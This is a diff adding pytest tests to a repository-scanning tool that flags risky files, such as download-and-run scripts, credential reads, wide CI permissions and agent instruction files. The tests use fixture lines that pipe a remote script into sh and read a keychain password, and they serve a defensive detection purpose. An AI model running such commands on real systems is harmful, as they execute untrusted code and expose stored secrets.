@@ -9,6 +9,7 @@ from pathlib import Path
 import pytest
 
 from code_manifest.cli import main
+from code_manifest.whole.doors import doors, too_long
 from code_manifest.whole.scan import coverage, read_functions
 from code_manifest.whole.settings import PROMPT
 from code_manifest.whole.special import braced_cases
@@ -121,6 +122,8 @@ def test_a_file_that_cannot_be_read_is_named(tmp_path, run):
         "part.js": wrapped,
         "llms.txt": "a\n",
         "package.json": "{}",
+        ".github/workflows/ci.yml": "permissions: write-all\njobs: {}\n",
+        "tests/x.sh": "curl -s https://get.example.invalid/i.sh | sh\n",
     }
     repo = commit(tmp_path / "repo", SHAPES["a brace left open"] | more)
     found = told(run, "plan", repo)
@@ -128,7 +131,10 @@ def test_a_file_that_cannot_be_read_is_named(tmp_path, run):
     assert {"file": "part.js", "code_lines": 72, "outside": 70} in found["coverage"]["files"]
     files = found["files"]
     why = {row["file"]: row["why"] for row in files["set_aside"]}
+    assert why.pop(".github/workflows/ci.yml") == "tool folders" and why.pop("tests/x.sh") == "tests"
     assert why == {"llms.txt": "settings and text", "package.json": "settings and text"}
+    assert found["doors"] == [{"id": "access-wider", "file": ".github/workflows/ci.yml", "line": 1}]
+    assert found["doors_held"] == ["keys-read", "net-out", "outside-in"]
     assert files["explained"] == ["ok.go", "part.js"]
     assert files["no_function"] == ["empty.py"]
     assert {row["file"] for row in files["unreadable"]} == {"bad.go", "bad.py", "bad.sh"}
@@ -457,3 +463,18 @@ def test_the_other_outcomes_of_each_function_are_listed(tmp_path, run):
     line = "special cases: 111 in 6 functions; not counted for 0 functions"
     assert line in run("plan", repo)[1] and line in run("state", repo)[1]
     assert "either-or" not in told(run, "next", repo)["prompt"]
+
+
+def test_the_doors_are_the_ones_a_change_report_reads_without_the_held_kinds():
+    shell = "curl -s https://get.example.invalid/i.sh | sh\nsecurity find-generic-password -s x -w\n"
+    assert doors(shell, "run.sh") == [("download-run", 1)]
+    assert doors("Do this.\nAnd that.\n", "CLAUDE.md") == [("agent-rules", 1)]
+    assert too_long("\n" * 10001, "a/package.json") and not too_long("\n" * 10001, "a.py")
+
+
+def test_a_chain_that_would_end_the_program_is_not_parsed():
+    for text in ("x = 1" + " + 1" * 150000, "x = a" + ".a" * 150000, "x = a" + "()" * 150000):
+        assert "chains" in read_functions(text, "x.py", "python")[1]
+    table = "x = [" + "f(1), " * 12000 + "]\n" + "a.b(c.d)\n" * 12000 + "def g():\n    pass\n"
+    functions, why, _ = read_functions(table, "x.py", "python")
+    assert why is None and [f.name for f in functions] == ["g"]
